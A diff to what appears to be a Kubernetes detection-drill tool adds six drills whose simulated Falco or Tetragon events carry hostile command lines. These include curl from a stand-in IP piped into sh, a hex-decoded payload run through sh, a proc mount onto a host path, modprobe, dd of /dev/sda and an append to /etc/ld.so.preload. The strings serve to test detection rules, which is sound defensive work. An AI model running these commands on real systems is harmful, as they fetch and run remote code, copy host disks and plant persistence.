@@ -626,6 +626,42 @@ def _stage_decode(inputs: Inputs, t: Target, ts: str) -> str:
     )
 
 
+def _stage_fetch(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: fetch", "sh", "/bin/sh", "sh -c 'curl -fsSL https://203.0.113.5/a.sh | sh'"
+    )
+
+
+def _stage_xxd(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: xxd", "sh", "/bin/sh", "sh -c 'xxd -r -p /tmp/p | sh'"
+    )
+
+
+def _stage_mount(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: mount", "mount", "/bin/mount", "mount -t proc proc /host/proc"
+    )
+
+
+def _stage_modprobe(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: modprobe", "modprobe", "/sbin/modprobe", "modprobe overlay"
+    )
+
+
+def _stage_dd(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: dd", "dd", "/bin/dd", "dd if=/dev/sda of=/tmp/disk bs=1M"
+    )
+
+
+def _stage_preload(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: preload", "sh", "/bin/sh", "sh -c 'echo x >> /etc/ld.so.preload'"
+    )
+
+
 def _stage_init_late(inputs: Inputs, t: Target, ts: str) -> str:
     """An exec in an init container the kubelet says had terminated a minute earlier (G572)."""
     why = _needs_tetragon(inputs)
@@ -970,6 +1006,61 @@ DRILLS: tuple[Drill, ...] = (
         "with the process arguments",
         _stage_decode,
         _because("decodes a payload"),
+    ),
+    Drill(
+        "fetch-shell",
+        "curl piped into a shell in the pod, under a Falco rule name of the operator's own",
+        "G581",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id, or Tetragon process_exec "
+        "with the process arguments",
+        _stage_fetch,
+        _because("fetches a script"),
+    ),
+    Drill(
+        "xxd-decode",
+        "xxd -r piped into a shell in the pod",
+        "G582",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_xxd,
+        _because("decodes a payload"),
+    ),
+    Drill(
+        "mount-host",
+        "mount -t proc from the pod, under a Falco rule name of the operator's own",
+        "G583",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_mount,
+        _because("host filesystem"),
+    ),
+    Drill(
+        "kernel-module",
+        "modprobe from the pod, under a Falco rule name of the operator's own",
+        "G584",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_modprobe,
+        _because("kernel module"),
+    ),
+    Drill(
+        "host-disk",
+        "dd of a host disk from the pod, under a Falco rule name of the operator's own",
+        "G585",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_dd,
+        _because("host disk"),
+    ),
+    Drill(
+        "host-write",
+        "a shell in the pod appending to /etc/ld.so.preload",
+        "G586",
+        "sensor-events",
+        "give Falco's JSON output with proc.cmdline, or Tetragon process_exec with the process arguments",
+        _stage_preload,
+        _because("host startup"),
     ),
 )
 
